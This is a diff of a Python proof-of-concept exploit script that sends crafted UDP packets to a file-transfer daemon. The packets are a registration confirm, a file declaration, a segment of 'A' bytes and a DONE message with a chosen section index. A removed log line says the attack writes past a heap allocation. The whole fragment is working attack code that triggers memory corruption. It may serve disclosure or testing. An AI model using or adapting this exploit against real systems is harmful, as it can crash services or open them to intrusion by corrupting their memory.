@@ -82,22 +82,17 @@ def main():
 
     uid = daemon_uid(sock, args.host, args.port, args.blocksize)
     if uid is None:
-        say("[-] no REGISTER reply; the daemon is not reachable")
-        return
+        sys.exit("[-] no REGISTER reply; the daemon is not reachable")
     say("[*] daemon uid from REGISTER: %s" % uid.hex())
 
-    sock.sendto(_announce(args.blocksize), (args.host, args.port))
     sock.sendto(_regconf(uid), (args.host, args.port))
     sock.sendto(_fileinfo(args.blocksize * 2, uid), (args.host, args.port))
     sock.sendto(_fileseg(b"A" * args.blocksize), (args.host, args.port))
 
-    say("[*] 2048 bytes declared, 1 section; sending DONE with section=%d"
-        % args.section)
+    say("[*] %d bytes declared, 1 section; sending DONE with section=%d"
+        % (args.blocksize * 2, args.section))
     sock.sendto(_done(args.section, uid), (args.host, args.port))
     sock.close()
-
-    say("[*] section_done[%d] = 1 was written past the allocation"
-        % args.section)
 
 
 if __name__ == "__main__":
